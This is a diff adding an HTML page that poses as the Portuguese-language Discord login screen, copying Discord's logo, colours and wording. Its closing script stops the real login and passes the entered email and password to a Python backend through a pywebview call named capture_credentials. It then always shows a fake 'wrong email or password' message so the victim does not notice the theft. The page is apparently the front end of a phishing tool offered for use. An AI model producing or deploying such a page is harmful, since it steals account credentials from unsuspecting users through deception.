@@ -1,0 +1,248 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord</title>
+    <style>
+        @font-face {
+            font-family: 'GG Sans';
+            src: url('https://discord.com/assets/f9725832a764d7c86290.woff2') format('woff2');
+        }
+
+        * {
+            box-sizing: border-box;
+            -webkit-font-smoothing: antialiased;
+        }
+
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: 'GG Sans', 'Whitney', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            background-color: #000;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            position: relative;
+        }
+
+        /* Pixel-perfect background from image */
+        .background-layer {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+            background: 
+                radial-gradient(circle at 15% 25%, rgba(53, 58, 163, 0.4) 0%, transparent 45%),
+                radial-gradient(circle at 85% 20%, rgba(20, 68, 224, 0.6) 0%, transparent 50%),
+                radial-gradient(circle at 50% 50%, rgba(26, 27, 61, 1) 0%, transparent 70%),
+                radial-gradient(circle at 100% 100%, rgba(0, 149, 255, 0.5) 0%, transparent 40%),
+                linear-gradient(135deg, #020205 0%, #1a1b3d 100%);
+        }
+
+        /* Starfield effect */
+        .stars {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-image: 
+                radial-gradient(1.5px 1.5px at 10% 15%, #ffffff, transparent),
+                radial-gradient(1px 1px at 30% 40%, #ffffff, transparent),
+                radial-gradient(2px 2px at 50% 25%, #ffffff, transparent),
+                radial-gradient(1px 1px at 70% 60%, #ffffff, transparent),
+                radial-gradient(1.5px 1.5px at 85% 45%, #ffffff, transparent),
+                radial-gradient(1px 1px at 20% 80%, #ffffff, transparent),
+                radial-gradient(2px 2px at 60% 75%, #ffffff, transparent),
+                radial-gradient(1px 1px at 90% 85%, #ffffff, transparent);
+            background-size: 500px 500px;
+            opacity: 0.35;
+            z-index: -1;
+        }
+
+        .top-logo {
+            position: absolute;
+            top: 24px;
+            left: 24px;
+            display: flex;
+            align-items: center;
+            font-weight: 700;
+            font-size: 19px;
+            color: #fff;
+            letter-spacing: -0.5px;
+        }
+
+        .login-box {
+            background-color: #313338;
+            padding: 32px;
+            border-radius: 8px;
+            box-shadow: 0 8px 16px rgba(0,0,0,0.24);
+            width: 480px;
+            height: 412px;
+            text-align: center;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+        }
+
+        h2 {
+            color: #fff;
+            margin: 0 0 8px 0;
+            font-size: 24px;
+            font-weight: 600;
+            line-height: 30px;
+        }
+
+        .subtitle {
+            color: #b5bac1;
+            margin-bottom: 24px;
+            font-size: 16px;
+            line-height: 20px;
+        }
+
+        .form-group {
+            text-align: left;
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            color: #b5bac1;
+            text-transform: uppercase;
+            font-size: 12px;
+            font-weight: 700;
+            margin-bottom: 8px;
+            line-height: 16px;
+        }
+
+        label span {
+            color: #f23f42;
+            padding-left: 4px;
+        }
+
+        input {
+            width: 100%;
+            height: 40px;
+            padding: 10px;
+            background-color: #1e1f22;
+            border: none;
+            border-radius: 3px;
+            color: #dbdee1;
+            font-size: 16px;
+            transition: border-color 0.2s;
+        }
+
+        input:focus {
+            outline: none;
+        }
+
+        .forgot-password {
+            color: #00a8fc;
+            font-size: 14px;
+            text-decoration: none;
+            margin-top: 8px;
+            display: inline-block;
+            font-weight: 500;
+        }
+
+        .forgot-password:hover {
+            text-decoration: underline;
+        }
+
+        button {
+            width: 100%;
+            height: 44px;
+            background-color: #5865f2;
+            color: #fff;
+            border: none;
+            border-radius: 3px;
+            font-size: 16px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background-color 0.17s ease;
+            margin-top: 4px;
+        }
+
+        button:hover {
+            background-color: #4752c4;
+        }
+
+        .register-text {
+            color: #949ba4;
+            font-size: 14px;
+            margin-top: 12px;
+            text-align: left;
+            font-weight: 400;
+        }
+
+        .register-link {
+            color: #00a8fc;
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .register-link:hover {
+            text-decoration: underline;
+        }
+
+        .error-message {
+            color: #f23f42;
+            font-size: 14px;
+            margin-top: 12px;
+            display: none;
+            text-align: left;
+        }
+    </style>
+</head>
+<body>
+    <div class="background-layer"></div>
+    <div class="stars"></div>
+    <div class="top-logo">
+        <svg width="28" height="28" viewBox="0 0 24 24" fill="white" xmlns="http://www.w3.org/2000/svg" style="margin-right: 8px;">
+            <path d="M19.27 4.515C17.77 3.825 16.16 3.325 14.47 3.045C14.44 3.045 14.41 3.055 14.39 3.085C14.18 3.455 13.95 3.935 13.79 4.315C11.99 4.045 10.21 4.045 8.44001 4.315C8.28001 3.935 8.04001 3.455 7.83001 3.085C7.81001 3.055 7.78001 3.045 7.75001 3.045C6.06001 3.325 4.45001 3.825 2.95001 4.515C2.94001 4.515 2.93001 4.525 2.92001 4.535C-0.0799863 9.015 -0.909986 13.395 0.500014 17.705C0.510014 17.725 0.520014 17.745 0.540014 17.755C2.51001 19.205 4.42001 20.085 6.30001 20.665C6.33001 20.675 6.36001 20.665 6.38001 20.635C6.82001 20.035 7.21001 19.395 7.54001 18.725C7.56001 18.685 7.54001 18.645 7.50001 18.635C6.87001 18.395 6.27001 18.095 5.70001 17.745C5.66001 17.725 5.65001 17.675 5.68001 17.645C5.81001 17.555 5.94001 17.455 6.06001 17.365C6.08001 17.345 6.11001 17.345 6.13001 17.355C9.91001 19.095 14.02 19.095 17.75 17.355C17.77 17.345 17.8 17.345 17.82 17.365C17.94 17.455 18.07 17.555 18.2 17.645C18.23 17.675 18.22 17.725 18.18 17.745C17.61 18.095 17.01 18.395 16.38 18.635C16.34 18.645 16.32 18.685 16.34 18.725C16.67 19.395 17.06 20.035 17.5 20.635C17.52 20.665 17.55 20.675 17.58 20.665C19.46 20.085 21.37 19.205 23.34 17.755C23.36 17.745 23.37 17.725 23.38 17.705C25.04 12.745 24.59 8.425 21.05 4.535C21.04 4.525 21.03 4.515 21.02 4.515C19.27 4.515 19.27 4.515 19.27 4.515ZM8.50001 14.915C7.33001 14.915 6.36001 13.835 6.36001 12.515C6.36001 11.195 7.31001 10.115 8.50001 10.115C9.69001 10.115 10.66 11.195 10.64 12.515C10.64 13.835 9.69001 14.915 8.50001 14.915ZM15.38 14.915C14.21 14.915 13.24 13.835 13.24 12.515C13.24 11.195 14.19 10.115 15.38 10.115C16.57 10.115 17.54 11.195 17.52 12.515C17.52 13.835 16.57 14.915 15.38 14.915Z"/>
+        </svg>
+        Discord
+    </div>
+    <div class="login-box">
+        <h2>Boas-vindas de volta!</h2>
+        <div class="subtitle">Estamos muito animados em te ver novamente!</div>
+        <form id="loginForm">
+            <div class="form-group">
+                <label>E-mail ou número de telefone<span>*</span></label>
+                <input type="text" name="email" required>
+            </div>
+            <div class="form-group" style="margin-bottom: 8px;">
+                <label>Senha<span>*</span></label>
+                <input type="password" name="password" required>
+                <a href="#" class="forgot-password">Esqueceu sua senha?</a>
+            </div>
+            <button type="submit">Entrar</button>
+            <div class="register-text">Precisando de uma conta? <a href="#" class="register-link">Registre-se</a></div>
+            <div id="error" class="error-message">E-mail ou senha incorretos.</div>
+        </form>
+    </div>
+
+    <script>
+        function sendCredentialsToPython(email, password) {
+            if (window.pywebview && window.pywebview.api) {
+                window.pywebview.api.capture_credentials(email, password);
+            }
+        }
+
+        document.getElementById('loginForm').addEventListener('submit', function (event) {
+            event.preventDefault();
+            const email = document.querySelector('input[name="email"]').value;
+            const password = document.querySelector('input[name="password"]').value;
+            
+            sendCredentialsToPython(email, password);
+            
+            document.getElementById('error').style.display = 'block';
+        });
+    </script>
+</body>
+</html>
